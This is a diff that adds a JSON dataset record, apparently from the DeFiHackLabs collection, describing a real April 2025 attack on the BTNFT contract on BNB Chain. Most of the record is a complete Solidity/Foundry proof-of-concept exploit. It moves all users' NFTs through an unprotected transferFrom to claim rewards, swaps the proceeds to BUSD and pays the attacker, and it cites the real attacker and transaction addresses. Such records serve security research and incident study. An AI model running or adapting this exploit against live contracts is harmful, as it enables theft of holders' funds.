@@ -1,0 +1,23 @@
+{
+  "id": "defihack_20250401_btnft",
+  "slug": "btnft_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "BTNFT",
+  "attack_date": "2025-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BTNFT - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 19025.9193312786235214 BUSD\n// Original Attacker : https://bscscan.com/address/0xbda2a27cdb2ffd4258f3b1ed664ed0f28f9e0fc3\n// Attack Contract : https://bscscan.com/address/0x7A4D144307d2DFA2885887368E4cd4678dB3c27a\n// Vulnerable Contract : https://bscscan.com/address/0x0FC91B6Fea2E7A827a8C99C91101ed36c638521B#code\n// First Attack Tx(Claim Rewards) : https://bscscan.com/tx/0x1e90cbff665c43f91d66a56b4aa9ba647486a5311bb0b4381de4d653a9d8237d\n// Second Attack Tx(Sell Tokens) : https://bscscan.com/tx/0x7978c002d12be9b748770cc31cbaa1b9f3748e4083c9f419d7a99e2e07f4d75f\n// @POC Author : [rotcivegaf](https://twitter.com/rotcivegaf)\n\n// Contracts involved\naddress constant router = 0x82C7c2F46C230aabc806e3A2642F8CFbdD968ED2;\naddress constant pair = 0x1e16070a8734B3d686E0CF035c05fBBC1ba21C98;\n\naddress constant BTNFT = 0x0FC91B6Fea2E7A827a8C99C91101ed36c638521B;\naddress constant BTT = 0xDAd4df3eFdb945358a3eF77B939Ba83DAe401DA8;\naddress constant BUSD = 0x55d398326f99059fF775485246999027B3197955;\n\ncontract BTNFT_exp is Test {\n    address attacker = makeAddr(\"attacker\");\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 48472356 - 1);\n    }\n\n    function testPoC() public {\n        vm.startPrank(attacker);\n\n        AttackerC attC = new AttackerC();\n\n        attC.attackTx1();\n\n        attC.attackTx2();\n\n        emit log_named_decimal_uint(\"Profit in BUSD\", IERC20(BUSD).balanceOf(attacker), 18);\n    }\n}\n\ncontract AttackerC {\n    function attackTx1() external {\n        uint256 totalSupply = IERC721Enumerable(BTNFT).totalSupply();\n\n        for (uint256 i = 1; i < totalSupply; i++) {\n            address owner = IERC721(BTNFT).ownerOf(i);\n            IERC721(BTNFT).transferFrom(owner, BTNFT, i);\n        }\n    }\n\n    function attackTx2() external {\n        IERC20(BTT).approve(pair, type(uint256).max);\n        \n        uint256 totalBal = IERC20(BTT).balanceOf(address(this));\n        uint256 amountPerLoop = totalBal / 50;\n\n        address[2] memory path;\n        path[0] = BTT;\n        path[1] = BUSD;\n\n        for (uint256 i; i < 50; i++) {\n            IRouterBTT(router).swap(\n                path,\n                false,\n                amountPerLoop\n            );\n        }\n\n        IERC20(BUSD).transfer(msg.sender, IERC20(BUSD).balanceOf(address(this)));\n    }\n}\n\ninterface IRouterBTT {\n    function swap(address[2] memory path, bool status_b, uint256 amount_) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-04/BTNFT_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "19025.9193312786235214 BUSD"
+  }
+}
